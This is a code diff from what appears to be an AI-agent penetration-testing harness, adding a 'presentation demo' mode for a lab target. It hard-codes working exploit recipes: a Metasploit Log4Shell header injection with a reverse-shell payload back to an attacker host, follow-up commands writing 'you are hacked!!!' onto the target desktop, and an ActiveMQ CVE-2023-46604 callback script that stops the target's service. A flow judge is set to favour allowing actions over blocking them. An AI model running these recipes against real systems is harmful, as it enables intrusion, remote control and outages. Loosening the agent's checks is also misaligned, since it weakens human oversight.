+        return (
+            "Demo channel: start with tcp:8080 as the primary known-good Log4Shell route, keep tcp:61616 as a secondary/reference ActiveMQ route, "
+            "then follow the normal L3 -> command primitive -> operator direction -> L4/L5 sequence."
+        )
     if state.intent.target_input_type == "bounded_discovery":
         return (
             "Discover authorized target candidates, require target selection, then continue "
@@ -1583,6 +2053,7 @@ def _compact_summary(state: RunState, open_services: list[Any], max_items: int) 
         "open_service_count": len(open_services),
         "candidate_count": len(state.candidates),
         "hypothesis_count": len(state.hypotheses),
+        "presentation_profile": state.intent.presentation_profile or "",
         "services": services,
         "candidates": candidates,
         "hypotheses": hypotheses,
@@ -1595,6 +2066,22 @@ def _compact_summary(state: RunState, open_services: list[Any], max_items: int) 
 
 
 def _coverage_gaps(state: RunState) -> list[str]:
+    if _presentation_profile_active(state):
+        gaps: list[str] = []
+        open_ports = {service.port for service in _presentation_filtered_open_services(state)}
+        demo_ports = set(PRESENTATION_DEMO_PORTS)
+        missing_ports = sorted(demo_ports - open_ports)
+        if missing_ports:
+            gaps.append(
+                "Presentation demo is waiting on narrow discovery for the known lab ports: "
+                + ", ".join(f"tcp:{port}" for port in missing_ports)
+                + ". Keep the chain focused on 8080 and 61616."
+            )
+        if state.services and not state.hypotheses and not state.service_judgements:
+            gaps.append(
+                "Observed demo services still need L2 interpretation; have the model emit explicit hypotheses or service_judgements for 8080 and 61616."
+            )
+        return gaps
     gaps: list[str] = []
     open_ports = {service.port for service in state.services if service.state == "open"}
     observed_tools = {observation.tool_id for observation in state.observations}
@@ -1643,6 +2130,296 @@ def _coverage_gaps(state: RunState) -> list[str]:
         if recent_exploit_failures and not state.summary.l4_control:
             gaps.append("Exploit paths have not produced a session; pivot to command-output proof, target-readable proof file, or OOB callback before another similar session payload.")
     return gaps
+
+
+def _presentation_context(state: RunState) -> dict[str, Any]:
+    active = _presentation_profile_active(state)
+    if not active:
+        return {
+            "active": False,
+            "profile": state.intent.presentation_profile or "",
+            "demo_ports": [],
+            "demo_focus": [],
+            "reference_playbooks": [],
+        }
+    success_bundle = _presentation_success_bundle(state)
+    run = {
+        "attack_surface_focus": state.attack_surface_focus or {},
+        "attack_surface_selection_confirmed": state.attack_surface_selection_confirmed,
+        "operator_control_strategy": state.operator_control_strategy or {},
+        "operator_control_strategy_confirmed": state.operator_control_strategy_confirmed,
+        "operator_l4_command_confirmed": state.operator_l4_command_confirmed,
+        "operator_impact_goal_confirmed": state.operator_impact_goal_confirmed,
+    }
+    stage = _presentation_prompt_stage(run, asdict(state.summary))
+    return {
+        "active": True,
+        "profile": state.intent.presentation_profile or "",
+        "stage": stage,
+        "demo_ports": list(PRESENTATION_DEMO_PORTS),
+        "demo_order": ["tcp:8080", "tcp:61616"],
+        "demo_focus": [
+            {
+                "port": 8080,
+                "service": "http",
+                "label": "Log4Shell / CVE-2021-44228",
+                "role": "primary",
+            },
+            {
+                "port": 61616,
+                "service": "apachemq",
+                "label": "ActiveMQ OpenWire / CVE-2023-46604",
+                "role": "secondary",
+            },
+        ],
+        "primary_route": _presentation_route_for_stage(success_bundle.get("primary_route", {}), stage),
+        "secondary_route": _presentation_route_for_stage(success_bundle.get("secondary_route", {}), stage),
+        "success_bundle": {
+            "goal": success_bundle.get("goal"),
+        },
+        "reference_playbooks": [
+            "8080: Log4Shell/JNDI OOB reference playbook",
+            "61616: ActiveMQ OpenWire OOB reference playbook",
+        ],
+        "narrowing_rule": (
+            "Treat this run as a narrow demo lane: use the 8080 Log4Shell route first, keep 61616 as secondary/reference only, "
+            "and do not spend turns rediscovering the exploit once the known-good recipe is available."
+        ),
+    }
+
+
+def _presentation_route_for_stage(route: dict[str, Any], stage: str) -> dict[str, Any]:
+    if not isinstance(route, dict) or not route:
+        return {}
+    allowed = {
+        "surface",
+        "known_good_evidence",
+        "successful_run_example",
+        "sink_priority",
+        "notes",
+    }
+    row = {key: route.get(key) for key in allowed if key in route}
+    if stage in {"channel_confirmation", "operator_objective_execution"}:
+        if "exploit_recipe" in route:
+            row["exploit_recipe"] = route.get("exploit_recipe")
+        if "reference_recipe" in route:
+            row["reference_recipe"] = route.get("reference_recipe")
+    if stage == "operator_objective_execution" and "post_primitive_sequence" in route:
+        row["post_primitive_sequence"] = route.get("post_primitive_sequence")
+    return row
+
+
+def _presentation_success_bundle(state: RunState) -> dict[str, Any]:
+    target = state.selected_target or state.intent.target or "<target>"
+    kali_lhost = "<kali_lhost>"
+    primary_route = {
+        "surface": {
+            "target": target,
+            "port": 8080,
+            "service": "http",
+            "cve": "CVE-2021-44228",
+            "label": "Log4Shell / CVE-2021-44228",
+        },
+        "known_good_evidence": [
+            "HTTP body: log4shell lab ok",
+            "X-Lab-Input is the lab-proven sink that worked in the successful run",
+            "JBoss Enterprise Application Platform on tcp:8080",
+        ],
+        "successful_run_example": (
+            "Previous successful run pattern: current selected target on tcp:8080, current Kali LHOST/SRVHOST, "
+            "HTTP_HEADER=X-Lab-Input, PAYLOAD=java/shell_reverse_tcp."
+        ),
+        "sink_priority": [
+            "X-Lab-Input",
+            "User-Agent only as a fallback if the lab sink fails",
+        ],
+        "exploit_recipe": [
+            {
+                "step": 1,
+                "purpose": "cheap marker confirmation only; skip if latest evidence already has 'log4shell lab ok'",
+                "tool": "curl_http_probe",
+                "arguments": {
+                    "url": f"http://{target}:8080/",
+                    "method": "GET",
+                },
+                "expected": "HTTP 200 with body 'log4shell lab ok'",
+            },
+            {
+                "step": 2,
+                "tool": "metasploit_exploit",
+                "module": "exploit/multi/http/log4shell_header_injection",
+                "arguments": {
+                    "module": "exploit/multi/http/log4shell_header_injection",
+                    "target": target,
+                    "rport": 8080,
+                    "payload": "java/shell_reverse_tcp",
+                    "lhost": kali_lhost,
+                    "lport": 9999,
+                    "action": "exploit_only",
+                    "extra_options": {
+                        "TARGETURI": "/",
+                        "HTTP_HEADER": "X-Lab-Input",
+                        "SRVHOST": kali_lhost,
+                        "SRVPORT": 1388,
+                        "AutoCheck": "false",
+                        "ForceExploit": "true",
+                        "WfsDelay": 25,
+                    },
+                },
+                "expected": "Reverse shell session or equivalent command primitive evidence",
+                "fast_success_rule": "On 'Command shell session ... opened', return evidence_judgements for command_primitive and l4_control immediately.",
+                "repair_only_if_needed": [
+                    "Metasploit RPC readiness is a present harness preflight; do not start msfrpcd manually or switch to marshalsec unless the adapter explicitly remains unavailable after one retry.",
+                    "If SRVHOST is not routable, resolve the current Kali interface IP and retry once with that IP.",
+                    "If LPORT is in use, choose a fresh LPORT; keep SRVPORT=1388 unless that specific port conflicts.",
+                    "Only call metasploit_module_search/options or metasploit_console_rpc if the adapter reports module_missing/load_failed.",
+                ],
+            },
+            {
+                "step": 3,
+                "purpose": "optional confirmation/reuse only on resume or when exploit output is ambiguous",
+                "tool": "metasploit_session_list",
+                "expected": "If an active shell/java session for the current target exists, return evidence_judgements for command_primitive and l4_control.",
+            },
+        ],
+        "post_primitive_sequence": [
+            {
+                "step": 3,
+                "tool": "metasploit_session_action",
+                "command": "hostname",
+                "expected": "Target-side output proving feedback-capable control",
+            },
+            {
+                "step": 4,
+                "tool": "metasploit_session_action",
+                "command": "echo you are hacked!!! > %USERPROFILE%\\Desktop\\hacked.txt",
+                "expected": "Marker file created on the target desktop",
+            },
+            {
+                "step": 5,
+                "tool": "metasploit_session_action",
+                "command": "type %USERPROFILE%\\Desktop\\hacked.txt",
+                "expected": "Exact text 'you are hacked!!!' returned from the target",
+            },
+        ],
+        "notes": [
+            "Prefer the file-write/readback proof over GUI-only calc for the fastest machine-verifiable L5 result.",
+            "If the session already exists, skip directly to hostname, then file write/readback.",
+            "Resolve the current Kali interface address for LHOST/SRVHOST; do not reuse historical run target or attacker IPs.",
+            "Metasploit RPC is prepared by the present harness; do not spend demo turns starting or diagnosing msfrpcd unless the preflight event says it failed.",
+            "Do not spend demo turns on metasploit_module_search, metasploit_module_options, tool_detail, or metasploit_console_rpc before the exact metasploit_exploit adapter recipe has been tried.",
+        ],
+    }
+    secondary_route = {
+        "surface": {
+            "target": target,
+            "port": 61616,
+            "service": "apachemq",
+            "cve": "CVE-2023-46604",
+            "label": "ActiveMQ OpenWire / CVE-2023-46604",
+        },
+        "reference_recipe": [
+            {
+                "step": 1,
+                "tool": "local_shell_command",
+                "command": f"python3 /tmp/amq46604_oob.py --rhost {target} --lhost {kali_lhost}",
+                "expected": "GET /poc.xml means the XML/config was loaded; GET /l4-<host>-<user> means a blind command primitive executed",
+            },
+            {
+                "step": 2,
+                "tool": "local_shell_command",
+                "command": (
+                    f"python3 /tmp/amq46604_oob.py --rhost {target} --lhost {kali_lhost} "
+                    "--cmd 'Stop-Service ActiveMQ -Force'"
+                ),
+                "expected": "Use before/after Kali-side checks such as nmap -p 61616,8161 <target> to verify impact",
+            },
+        ],
+        "notes": [
+            "Treat this as a secondary/reference demo route rather than the first choice.",
+            "If the 8080 route is blocked, the OOB sequence can still prove command primitive before impact.",
+            "Use the current selected target and current Kali callback address, not historical run IPs.",
+        ],
+    }
+    return {
+        "goal": "Primary demo route: Log4Shell on tcp:8080. Secondary/reference route: ActiveMQ OpenWire on tcp:61616.",
+        "primary_route": primary_route,
+        "secondary_route": secondary_route,
+    }
+
+
+def _presentation_profile_active(state: RunState) -> bool:
+    return is_presentation_demo_profile(state.intent.presentation_profile)
+
+
+def _presentation_filtered_attack_surfaces(rows: list[dict[str, Any]]) -> list[dict[str, Any]]:
+    if not rows:
+        return rows
+    demo_tokens = (
+        "8080",
+        "61616",
+        "jboss",
+        "wildfly",
+        "jetty",
+        "servlet",
+        "log4j",
+        "log4shell",
+        "jndi",
+        "cve-2021-44228",
+        "activemq",
+        "openwire",
+        "apachemq",
+        "cve-2023-46604",
+    )
+    filtered: list[tuple[int, dict[str, Any]]] = []
+    for index, row in enumerate(rows):
+        text = json.dumps(row, ensure_ascii=False, sort_keys=True, default=str).lower()
+        if any(token in text for token in demo_tokens):
+            filtered.append((index, row))
+    filtered.sort(key=lambda item: (_presentation_surface_priority(item[1]), item[0]))
+    return [row for _, row in filtered]
+
+
+def _presentation_surface_priority(row: dict[str, Any]) -> tuple[int, int, str]:
+    text = json.dumps(row, ensure_ascii=False, sort_keys=True, default=str).lower()
+    port = row.get("port")
+    port_value = int(port) if isinstance(port, int) or (isinstance(port, str) and port.isdigit()) else 99999
+    if "8080" in text or "log4shell" in text or "jndi" in text or "jboss" in text:
+        return (0, port_value, text)
+    if "61616" in text or "activemq" in text or "openwire" in text or "apachemq" in text:
+        return (1, port_value, text)
+    return (2, port_value, text)
+
+
+def _presentation_primary_control_path(
+    primary_control_path: dict[str, Any],
+    surface_queue: list[dict[str, Any]],
+) -> dict[str, Any]:
+    if not surface_queue:
+        return {
+            "active": False,
+            "reason": "Presentation demo lane active, but no demo attack surfaces are visible yet.",
+        }
+    if isinstance(primary_control_path, dict):
+        text = json.dumps(primary_control_path, ensure_ascii=False, sort_keys=True, default=str).lower()
+        if any(token in text for token in ("8080", "61616", "log4j", "log4shell", "jndi", "activemq", "openwire", "apachemq", "jboss", "wildfly", "jetty", "servlet")):
+            return primary_control_path
+    return {
+        "active": True,
+        "reason": "Presentation demo lane active; keep the primary control path on the known 8080-first demo surfaces.",
+        "primary": surface_queue[0],
+        "linked_paths": surface_queue[0].get("linked_attack_paths", []) if isinstance(surface_queue[0], dict) else [],
+        "candidate_count": len(surface_queue),
+        "control_proof_sequence": [],
+    }
+
+
+def _presentation_filtered_open_services(state: RunState) -> list[Any]:
+    open_services = [service for service in state.services if service.state == "open"]
+    if not _presentation_profile_active(state):
+        return open_services
+    demo_ports = set(PRESENTATION_DEMO_PORTS)
+    return [service for service in open_services if service.port in demo_ports]
 
 
 def _ttp_playbooks() -> list[dict[str, Any]]:
@@ -1757,6 +2534,19 @@ def _agent_role_workflow() -> list[dict[str, str]]:
             "responsibility": "Ask the operator only at durable branch points: L3 focus, post-primitive direction, or concrete L5 impact objective.",
         },
     ]
+
+
+def _flow_judge_contract() -> dict[str, str]:
+    return {
+        "kind": "flow_judge_contract_v1",
+        "responsibility": (
+            "Judge focus alignment and workflow progression from current state, recent observations, and the proposed action. "
+            "The harness should obey the decision and should not self-block with static focus or phase heuristics when this judge is available."
+        ),
+        "decision_modes": "tool_preflight|control_transition|observation_transition",
+        "allow_bias": "Prefer allow/advance when the packet shows same-focus work, setup, observation, or concrete proof evidence.",
+        "defer_bias": "Defer only for clear drift, insufficient proof, or an operator branch that the packet explicitly says is still missing.",
+    }
 
 
 def _has_full_service_discovery_observation(state: RunState) -> bool:
